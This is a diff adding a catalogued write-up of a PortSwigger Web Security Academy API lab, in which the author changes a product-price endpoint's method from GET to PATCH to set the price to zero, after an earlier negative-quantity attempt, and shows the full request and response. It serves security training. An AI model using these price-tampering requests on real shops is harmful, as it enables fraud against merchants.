@@ -1,0 +1,18 @@
+id: wsa/api/lab-01.md
+title: Lab 01
+category: Payloads
+tool: null
+vuln_class: Api
+tags:
+- wsa
+- api
+source_repo: Web-Security-Academy-Series
+source_path: api/lab-01.md
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/api/lab-01.md
+source_license: GPL-3.0-or-later
+upstream_hash: 59d0e0aa09b6fb6bfd072fb77a5a562b5921a21d17d33b2bfd6109072efe61fa
+ingest_hash: c6d1c94b016dd3ac59db252a735ca89beaf4923697d2fb04391ae14b9da7c165
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "## [1. Finding and exploiting an unused API endpoint](https://portswigger.net/web-security/api-testing/lab-exploiting-unused-api-endpoint)\n\n### To solve the lab, exploit a hidden API endpoint to buy a **Lightweight l33t Leather Jacket**. You can log in to your own account using the following credentials: `wiener:peter`.\n\n</br>\n\n``` Required knowledge\nTo solve this lab, you'll need to know:\n- How to use error messages to construct a valid request.\n- How HTTP methods are used by RESTful APIs.\n- How changing the HTTP method can reveal additional functionality.\nThese points are covered in our [API Testing](https://portswigger.net/web-security/api-testing) Academy topic.\n```\n#### Methodology\nused content discovery to find `GET /api/products/1/price`\nsent it to repeater, turns out I had to logon to be able to change the request method\nI knew that was neccessary cause the goal of the lab.\n\nFirst attempt - sorta worked\nNeeded to trick the app into selling me the jacket for free, so I\nturned on intercept, selected the jacket, changed quantity to -1\nto reduce the price to $0.00 and I may of changed to the PUT method\nthen went to my cart, and proceeded to check out and it worked, sorta, but did not solve the lab\n\n#### What worked:\n\nvisited the page `GET /api/products/1/price HTTP/2`\nsent to it to the **Repeater** tab, change the method for the API request from `GET` to `PATCH`\nI forgot about Patch.\nthen changed the Content-Type header to reflect the fact I'm working with JSON structured data\n`Content-Type: application/json`\n\nSending the request in repeater:\nit's not `POST /cart/checkout HTTP/2`\n```json\n{\"price\":\"$0.00\",\"message\":\"&#x1F525; only 1 dolla remaining! &#x1F525;\"}\n```\nThe price is supposed to be $0, cause your balance is 0\n\nThe request method to use is actually **PATCH:** \n`PATCH /api/products/1/price HTTP/2`\n```json\n{\"price\":0}\n```\n\nso the request looks like this:\n```http\nPATCH /api/products/1/price HTTP/2\nHost: 0ad7004304fb74b68107f3d6005f0047.web-security-academy.net\nCookie: session=h5RTpdBMdr4rJVE7ETigcxJg1Xmuly2Z\nReferer: https://0ad7004304fb74b68107f3d6005f0047.web-security-academy.net/product?productId=1\nContent-Type: application/json\nContent-Length: 11\n\n{\"price\":0}\n```\n\nAnd the response is\n```http\nHTTP/2 200 OK\nContent-Type: application/json; charset=utf-8\nX-Frame-Options: SAMEORIGIN\nContent-Length: 17\n\n{\"price\":\"$0.00\"}\n```\n\nall that was left was to...\nGo to Burp's browser, reload the leather jacket product page. Notice that the price of the leather jacket is now `$0.00`.\nAdd the leather jacket to your basket.\nGo to your basket and click **Place order** to solve the lab."
